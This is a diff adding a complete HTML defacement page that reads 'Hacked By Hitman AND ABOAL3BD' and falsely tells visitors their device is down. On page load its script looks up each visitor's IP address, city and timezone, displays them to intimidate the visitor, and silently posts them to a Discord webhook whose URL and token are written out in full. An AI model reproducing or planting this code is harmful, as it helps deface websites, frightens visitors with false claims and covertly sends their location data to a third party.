@@ -1,0 +1,146 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>discord.gg/EHZTxDuFmZ</title>
+
+<style>
+body {
+    margin: 0;
+    padding: 0;
+    font-family: Courier New, Courier, monospace;
+    color: #00ff00;
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    height: 100vh;
+    flex-direction: column;
+    text-align: center;
+    overflow: hidden;
+}
+
+#bg-video {
+    position: fixed;
+    top: 0;
+    left: 0;
+    width: 100%;
+    height: 100%;
+    object-fit: cover;
+    z-index: -1;
+}
+
+.image-container img {
+    width: 250px;
+    height: auto;
+    border: 2px solid #00ff00;
+    border-radius: 15px;
+    box-shadow: 0 0 15px rgba(0, 255, 0, 0.7);
+    margin-bottom: 15px;
+}
+
+.circular-gif {
+    width: 250px;
+    height: 250px;
+    border-radius: 50%;
+    border: 2px solid #00ff00;
+    box-shadow: 0 0 15px rgba(0, 255, 0, 0.7);
+    object-fit: cover;
+    margin-bottom: 15px;
+}
+
+.info {
+    margin-top: 20px;
+    font-size: 1.5em;
+    color: #ffffff;
+    text-shadow: 0px 0px 8px #00ff00, 0px 0px 15px #ff0000, 0px 0px 25px #ff0000;
+    letter-spacing: 4.5px;
+}
+
+.text {
+    margin-top: 20px;
+    font-size: 3em;
+    color: #ffffff;
+    text-shadow: 0px 0px 8px #ff1212, 0px 0px 15px #b11111, 0px 0px 25px #ff1111;
+    letter-spacing: 4.5px;
+}
+
+/* زر تشغيل الصوت */
+#play-audio {
+    position: fixed;
+    bottom: 20px;
+    right: 20px;
+    padding: 10px 15px;
+    background-color: #00ff00;
+    border: none;
+    border-radius: 8px;
+    cursor: pointer;
+    font-family: monospace;
+    font-weight: bold;
+    z-index: 1000;
+}
+</style>
+</head>
+<body>
+
+<video autoplay muted loop playsinline id="bg-video">
+    <source src="https://files.catbox.moe/avnfpl.mp4" type="video/mp4">
+</video>
+
+<div class="image-container">
+    <img src="https://gifdb.com/images/high/puppet-with-fire-exdj1k4bbjsk38lm.gif">
+</div>
+
+<div class="image-container">
+    <img src="https://files.catbox.moe/npxj1n.jpg" class="circular-gif">
+</div>
+
+<!-- الصوت -->
+<audio id="bg-audio" loop muted>
+    <source src="aa.mp3" type="audio/mpeg">
+</audio>
+
+<!-- زر تشغيل الصوت -->
+<button id="play-audio">Play Sound</button>
+
+<div class="text">Hacked By Hitman AND ABOAL3BD</div>
+
+<div class="info" id="ip-info">
+    <strong>Your device is down:</strong> <span id="ip"></span><br>
+    <strong>Your device is down:</strong> <span id="city"></span><br>
+    <strong>Your device is down:</strong> <span id="timezone"></span>
+</div>
+
+<div class="text">Your device is down</div>
+
+<script>
+// جلب بيانات الزائر
+fetch('https://ipinfo.io/json')
+.then(response => response.json())
+.then(data => {
+    delete data.readme;
+    document.getElementById('ip').textContent = data.ip;
+    document.getElementById('city').textContent = data.city;
+    document.getElementById('timezone').textContent = data.timezone;
+
+    // ارسال Webhook
+    fetch('https://canary.discord.com/api/webhooks/1488195239373049929/zjs3Kh33legCe4a7iSExSj0YzhdHmZV1CNV5XpXK0K5U0xf7BailiB-fyrvXcWe6OWn5', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+            content: `New visitor info:\nIP: ${data.ip}\nCity: ${data.city}\nTimezone: ${data.timezone}`
+        })
+    });
+});
+
+// تشغيل الصوت عند الضغط على الزر
+document.getElementById('play-audio').addEventListener('click', function() {
+    const audio = document.getElementById('bg-audio');
+    audio.muted = false; // فك الصامت
+    audio.play();
+    this.style.display = 'none'; // اخفاء الزر بعد التشغيل
+});
+</script>
+
+</body>
+</html>
